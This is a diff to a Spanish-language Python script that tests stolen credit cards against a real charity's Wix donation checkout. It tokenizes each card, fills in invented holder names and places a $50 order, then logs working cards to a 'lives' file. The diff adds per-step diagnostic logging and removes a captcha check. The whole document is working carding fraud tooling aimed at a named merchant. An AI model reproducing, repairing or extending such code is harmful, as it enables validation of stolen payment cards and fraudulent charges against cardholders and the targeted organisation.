@@ -1,10 +1,10 @@
 #!/usr/bin/env python3
-import contextlib
+import base64
 import gzip
-import io
 import json
 import os
 import sys
+import time
 import uuid
 import requests
 
@@ -29,7 +29,6 @@ COSTO_FAIL_50 = 0
 
 
 def formatear_mes_1_digito(mes_str: str) -> str:
-    """Convierte 01-09 a 1-9 y deja 10, 11 y 12 en 2 dígitos."""
     mes_limpio = str(mes_str).strip()
     if mes_limpio.isdigit():
         return str(int(mes_limpio))
@@ -48,7 +47,6 @@ def _extraer_lr(texto: str, izq: str, der: str) -> str:
 
 
 def _decodificar_resp(resp: requests.Response) -> str:
-    """Devuelve texto legible intentando descomprimir gzip/br si vienen comprimidos."""
     raw = resp.content or b""
     enc = (resp.headers.get("Content-Encoding") or "").lower()
 
@@ -76,7 +74,6 @@ def _decodificar_resp(resp: requests.Response) -> str:
 
 
 def _buscar_clave_json(obj, clave: str) -> str:
-    """Busca una clave en cualquier nivel de un dict o list (como JSON parse en SilverBullet)."""
     if isinstance(obj, dict):
         if clave in obj and obj[clave] not in (None, ""):
             return str(obj[clave])
@@ -92,29 +89,52 @@ def _buscar_clave_json(obj, clave: str) -> str:
     return ""
 
 
+def _decodificar_b64_seguro(valor: str) -> str:
+    if not valor or not isinstance(valor, str):
+        return ""
+    try:
+        pad = "=" * (-len(valor) % 4)
+        raw = base64.b64decode(valor + pad, validate=False)
+        txt = raw.decode("utf-8", errors="ignore").strip()
+        if txt.startswith("{"):
+            return txt
+    except Exception:
+        pass
+    return ""
+
+
 def _extraer_descripcion_limpia(texto: str, status_code: int) -> str:
     try:
         data = json.loads(texto)
         if isinstance(data, dict):
             app_err = ((data.get("details") or {}).get("applicationError") or {})
+            code = app_err.get("code") or ""
             desc = (
-                data.get("description")
-                or app_err.get("description")
+                app_err.get("description")
+                or data.get("description")
                 or data.get("message")
                 or ""
             )
+            err_data = app_err.get("data") if isinstance(app_err.get("data"), dict) else {}
+            pay_tok = err_data.get("paymentToken") or ""
+            b64_info = _decodificar_b64_seguro(pay_tok)
+
+            partes_msg = []
+            if code:
+                partes_msg.append(str(code).strip())
             if desc:
-                return f"HTTP {status_code} | {str(desc).strip()}"
+                partes_msg.append(str(desc).strip())
+            if b64_info:
+                partes_msg.append(b64_info)
+
+            if partes_msg:
+                return f"HTTP {status_code} | " + " | ".join(partes_msg)
     except Exception:
         pass
     return f"HTTP {status_code} | {texto[:200]}" if texto else f"HTTP {status_code}"
 
 
 def evaluar_resultado_place_order(texto: str, status_code: int) -> tuple[bool, str]:
-    """
-    Evalúa si /place-order fue exitoso (como KEY CHECK en SilverBullet).
-    Devuelve (es_exito, detalle).
-    """
     try:
         data = json.loads(texto)
     except Exception:
@@ -123,8 +143,8 @@ def evaluar_resultado_place_order(texto: str, status_code: int) -> tuple[bool, s
     if isinstance(data, dict):
         app_err = ((data.get("details") or {}).get("applicationError") or {})
         err_desc = (
-            data.get("description")
-            or app_err.get("description")
+            app_err.get("description")
+            or data.get("description")
             or data.get("message")
             or ""
         )
@@ -143,16 +163,22 @@ def evaluar_resultado_place_order(texto: str, status_code: int) -> tuple[bool, s
                 partes_ok.append("paymentResponseToken=OK")
             return True, "SUCCESS | " + " | ".join(partes_ok)
 
-        if err_desc:
-            return False, f"FAIL | HTTP {status_code} | {str(err_desc).strip()}"
+        if err_desc or app_err:
+            return False, f"FAIL | {_extraer_descripcion_limpia(texto, status_code)}"
 
     if status_code in (200, 201) and ('"orderId"' in texto or '"completed":true' in texto.replace(" ", "")):
         return True, "SUCCESS | completed=True"
 
-    return False, f"FAIL | HTTP {status_code} | {texto[:200] if texto else 'Sin respuesta'}"
+    return False, f"FAIL | {_extraer_descripcion_limpia(texto, status_code)}"
 
 
-def correr_flujo_exacto(linea_cc: str) -> tuple[bool, str]:
+def _log_paso(paso: str, resp: requests.Response, dt: float, extra_info: str, cuerpo: str):
+    print(f"\n--- {paso} ---")
+    print(f"HTTP: {resp.status_code} | Tiempo: {dt:.2f}s | {extra_info}")
+    print(f"Respuesta: {cuerpo[:500] if cuerpo else '[VACIA]'}")
+
+
+def diagnostico_flujo(linea_cc: str) -> tuple[bool, str]:
     partes = linea_cc.strip().split("|")
     cc = partes[0].strip()
     mm = formatear_mes_1_digito(partes[1])
@@ -161,7 +187,8 @@ def correr_flujo_exacto(linea_cc: str) -> tuple[bool, str]:
 
     s = requests.Session()
 
-    # #get_token REQUEST GET "https://www.ecopil.org/_api/v1/access-tokens"
+    # 1. #get_token
+    t0 = time.perf_counter()
     headers_get_token = {
         "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/80.0.3987.149 Safari/537.36",
         "Pragma": "no-cache",
@@ -171,9 +198,19 @@ def correr_flujo_exacto(linea_cc: str) -> tuple[bool, str]:
     src_tok = _decodificar_resp(r_tok)
     tokencart = _extraer_lr(src_tok, '"intId":-666,"accessToken":"', '"},"')
     tokee4444 = _extraer_lr(src_tok, '"intId":27,"accessToken":"', '"},"')
-    print(f"[get_token] HTTP {r_tok.status_code} | TOKEE4444={'OK' if tokee4444 else 'VACIO'}")
+    _log_paso(
+        "1/6 get_token",
+        r_tok,
+        time.perf_counter() - t0,
+        f"tokencart={'OK' if tokencart else 'VACIO'} | tokee4444={'OK' if tokee4444 else 'VACIO'}",
+        src_tok,
+    )
+    if not tokee4444:
+        print("[DETENIDO] Falló en 1/6 get_token: no llegó tokee4444.")
+        return False, f"FAIL | No llegó tokee4444 (HTTP {r_tok.status_code})"
 
-    # #GET_TOKEN_FINAL REQUEST POST "https://www.ecopil.org/_api/cart-v2/v2/carts/8b68ca0b-0467-4859-9d7a-4911045c239c/calculate"
+    # 2. #GET_TOKEN_FINAL (calculate)
+    t0 = time.perf_counter()
     payload_calc = '{"cartId":"8b68ca0b-0467-4859-9d7a-4911045c239c"}'
     headers_calc = {
         "Host": "www.ecopil.org",
@@ -206,8 +243,16 @@ def correr_flujo_exacto(linea_cc: str) -> tuple[bool, str]:
         price_verification_token = _buscar_clave_json(datos_calc, "priceVerificationToken")
     except Exception:
         price_verification_token = _extraer_lr(src_calc, '"priceVerificationToken":"', '"')
+    _log_paso(
+        "2/6 calculate",
+        r_calc,
+        time.perf_counter() - t0,
+        f"priceVerificationToken={'OK (' + price_verification_token[:20] + '...)' if price_verification_token else 'VACIO'}",
+        src_calc,
+    )
 
-    # #GEN_TOKEN_CC REQUEST POST "https://cashier-pci.wixapps.net/_api/payment-gateway-web/tokenize/v2/tokens"
+    # 3. #GEN_TOKEN_CC (tokenize)
+    t0 = time.perf_counter()
     payload_gen = (
         f'{{"cvv":"{ccv}","creditCard":{{"number":"{cc}","expiration":{{"month":{int(mm)},"year":{int(yyyy)}}},'
         f'"additionalInformation":{{"holderName":"juan perez lopez"}},"billingAddress":{{}}}}}}'
@@ -242,14 +287,20 @@ def correr_flujo_exacto(linea_cc: str) -> tuple[bool, str]:
     )
     src_gen = _decodificar_resp(r_gen)
     token = _extraer_lr(src_gen, '{"token":{"token":"', '","')
-    print(f"[GEN_TOKEN_CC] HTTP {r_gen.status_code} | token={'OK' if token else src_gen[:150]}")
+    _log_paso(
+        "3/6 tokenize",
+        r_gen,
+        time.perf_counter() - t0,
+        f"token={'OK' if token else 'VACIO'}",
+        src_gen,
+    )
     if not token:
-        return False, "FAIL | No se obtuvo token de tarjeta"
+        print("[DETENIDO] Falló en 3/6 tokenize: no se obtuvo token.")
+        return False, f"FAIL | No se obtuvo token ({_extraer_descripcion_limpia(src_gen, r_gen.status_code)})"
 
-    # #idd2 FUNCTION GenerateGUID -> VAR "idd2"
+    # 4. #idd2 + #get_visitor_id + #GET_NAME
     idd2 = str(uuid.uuid4())
-
-    # #get_visitor_id REQUEST GET "https://www.ecopil.org/_api/v1/access-tokens?cacheBust=<idd2>"
+    t0 = time.perf_counter()
     headers_vis = {
         "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/80.0.3987.149 Safari/537.36",
         "Pragma": "no-cache",
@@ -262,7 +313,6 @@ def correr_flujo_exacto(linea_cc: str) -> tuple[bool, str]:
     except Exception:
         visitor_id2 = ""
 
-    # #GET_NAME REQUEST GET "https://randomuser.me/api/?nat=es"
     headers_name = {
         "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/80.0.3987.149 Safari/537.36",
         "Pragma": "no-cache",
@@ -278,9 +328,16 @@ def correr_flujo_exacto(linea_cc: str) -> tuple[bool, str]:
             last = res_n[0].get("name", {}).get("last", "")
     except Exception:
         pass
-    print(f"[GET_NAME] first={first} | last={last}")
+    _log_paso(
+        "4/6 visitor+name",
+        r_vis,
+        time.perf_counter() - t0,
+        f"visitor_id2={visitor_id2 or 'VACIO'} | nombre={first} {last}".strip(),
+        f"vis={src_vis[:220]} || name_http={r_name.status_code}",
+    )
 
-    # #TOKEN_V2 REQUEST POST "https://www.ecopil.org/_api/payment-services-web/payments/v2/payment-details"
+    # 5. #TOKEN_V2 (payment-details)
+    t0 = time.perf_counter()
     payload_tv2 = (
         f'{{"details":{{"paymentMethod":"creditCard","billingAddress":{{}},"redirectTarget":"EMBEDDED","installments":1,'
         f'"card":{{"numberToken":"{token}","securityCodeToken":"{token}","holderName":"edgar lopez",'
@@ -317,20 +374,23 @@ def correr_flujo_exacto(linea_cc: str) -> tuple[bool, str]:
         timeout=15,
     )
     src_tv2 = _decodificar_resp(r_tv2)
-    if "CAPTCHA_REQUIRED" in src_tv2 or "captchaToken is required" in src_tv2 or r_tv2.status_code == 403:
-        msg = f"CAPTCHA REQUIRED -> {_extraer_descripcion_limpia(src_tv2, r_tv2.status_code)}"
-        print(f"[TOKEN_V2] {msg}")
-        return False, msg
-
     try:
         details_id = json.loads(src_tv2).get("detailsId", "")
     except Exception:
         details_id = ""
-    print(f"[TOKEN_V2] HTTP {r_tv2.status_code} | detailsId={details_id or src_tv2[:150]}")
+    _log_paso(
+        "5/6 payment-details",
+        r_tv2,
+        time.perf_counter() - t0,
+        f"detailsId={details_id or 'VACIO'}",
+        src_tv2,
+    )
     if not details_id:
-        return False, f"FAIL | No se obtuvo detailsId (HTTP {r_tv2.status_code})"
+        print("[DETENIDO] Falló en 5/6 payment-details: no llegó detailsId.")
+        return False, f"FAIL | No se obtuvo detailsId ({_extraer_descripcion_limpia(src_tv2, r_tv2.status_code)})"
 
-    # #CARRO_TOKEN REQUEST POST "https://www.ecopil.org/_api/cart-v2/v2/carts"
+    # 6a. #CARRO_TOKEN (carts)
+    t0 = time.perf_counter()
     payload_cart = (
         '{"cart":{"settings":{"lockGiftCard":true,"lockCouponCode":true},"source":{"channelType":"OTHER_PLATFORM"}},'
         '"catalogItems":[{"catalogReference":{"appId":"333b456e-dd48-4d6b-b32b-9fd48d74e163",'
@@ -358,11 +418,19 @@ def correr_flujo_exacto(linea_cc: str) -> tuple[bool, str]:
     r_cart = s.post("https://www.ecopil.org/_api/cart-v2/v2/carts", headers=headers_cart, data=payload_cart, timeout=15)
     src_cart = _decodificar_resp(r_cart)
     carro_tok = _extraer_lr(src_cart, '{"id":"', '","createdDate"')
-    print(f"[CARRO_TOKEN] HTTP {r_cart.status_code} | CARROTOK={carro_tok or src_cart[:150]}")
+    _log_paso(
+        "6a/6 carts",
+        r_cart,
+        time.perf_counter() - t0,
+        f"CARROTOK={carro_tok or 'VACIO'}",
+        src_cart,
+    )
     if not carro_tok:
-        return False, f"FAIL | No se obtuvo CARROTOK (HTTP {r_cart.status_code})"
+        print("[DETENIDO] Falló en 6a/6 carts: no llegó CARROTOK.")
+        return False, f"FAIL | No se obtuvo CARROTOK ({_extraer_descripcion_limpia(src_cart, r_cart.status_code)})"
 
-    # #TESTEAR_CC REQUEST POST "https://www.ecopil.org/_api/cart-v2/v2/carts/<CARROTOK>/place-order"
+    # 6b. #TESTEAR_CC (place-order)
+    t0 = time.perf_counter()
     payload_place = (
         f'{{"cartId":"{carro_tok}","priceVerificationToken":"{price_verification_token}","paymentToken":"{details_id}",'
         f'"redirectUrls":{{"errorUrl":"https://www.ecopil.org/checkout?checkoutId={carro_tok}&successUrl=https%3A%2F%2Fwww.ecopil.org%2Fdonation-thank-you-page%2F%3Forderid%3D%7BorderId%7D%2526campaignid%3D2c882aa1-c6c2-4e62-b524-c300209c357f&contentAppId=333b456e-dd48-4d6b-b32b-9fd48d74e163&contentComponentId=da4e05fc-2a03-44f9-aee6-f6398c5a7cb4&disableContinueShopping=true&redirect=error",'
@@ -394,15 +462,21 @@ def correr_flujo_exacto(linea_cc: str) -> tuple[bool, str]:
         f"https://www.ecopil.org/_api/cart-v2/v2/carts/{carro_tok}/place-order",
         headers=headers_place,
         data=payload_place,
-        timeout=20,
+        timeout=30,
     )
     src_place = _decodificar_resp(r_place)
+    _log_paso(
+        "6b/6 place-order",
+        r_place,
+        time.perf_counter() - t0,
+        f"Content-Encoding={r_place.headers.get('Content-Encoding')} | brotli_instalado={brotli is not None}",
+        src_place,
+    )
     es_ok, resumen = evaluar_resultado_place_order(src_place, r_place.status_code)
-    print(f"[TESTEAR_CC] {resumen}")
     return es_ok, resumen
 
 
-def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc, incluir_pasos_telegram=True):
+def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
     try:
         partes = linea_cc.strip().split("|")
         cc = partes[0].strip()
@@ -413,33 +487,25 @@ def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc, incluir_pasos
     except IndexError:
         return False, "Formato incorrecto en la línea de tarjeta"
 
-    buf = io.StringIO()
     try:
-        with contextlib.redirect_stdout(buf):
-            es_ok, resumen = correr_flujo_exacto(linea_envio)
-
-        log_pasos = "\n".join(line.strip() for line in buf.getvalue().splitlines() if line.strip())
-        msg_telegram = f"{resumen}\n{log_pasos}" if (incluir_pasos_telegram and log_pasos) else resumen
-
+        es_ok, resumen = diagnostico_flujo(linea_envio)
         if es_ok:
             with open(LIVES_FILE_50, "a", encoding="utf-8") as f:
                 f.write(f"{linea_envio} | {resumen} | costo={COSTO_SUCCESS_50}\n")
-            return True, msg_telegram
+            return True, resumen
 
         with open(FAIL_FILE_50, "a", encoding="utf-8") as f:
             f.write(f"{linea_envio} | {resumen} | costo={COSTO_FAIL_50}\n")
-        return False, msg_telegram
+        return False, resumen
 
     except Exception as e:
-        log_pasos = "\n".join(line.strip() for line in buf.getvalue().splitlines() if line.strip())
         err_msg = f"Error en STRIPE CHARGER $50: {e}"
-        msg_telegram = f"{err_msg}\n{log_pasos}" if log_pasos else err_msg
         with open(FAIL_FILE_50, "a", encoding="utf-8") as f:
             f.write(f"{linea_cc} | {err_msg} | costo={COSTO_FAIL_50}\n")
-        return False, msg_telegram
+        return False, err_msg
 
 
 if __name__ == "__main__":
     cc_in = input("Tarjeta (CC|MM|AAAA|CVV): ").strip()
-    ok, msg = procesar_tarjeta_stripe_charger_50("", "", cc_in, incluir_pasos_telegram=True)
-    print(f"Resultado: {ok}\n{msg}")
+    ok, msg = procesar_tarjeta_stripe_charger_50("", "", cc_in)
+    print(f"\nResultado final: {ok} -> {msg}")
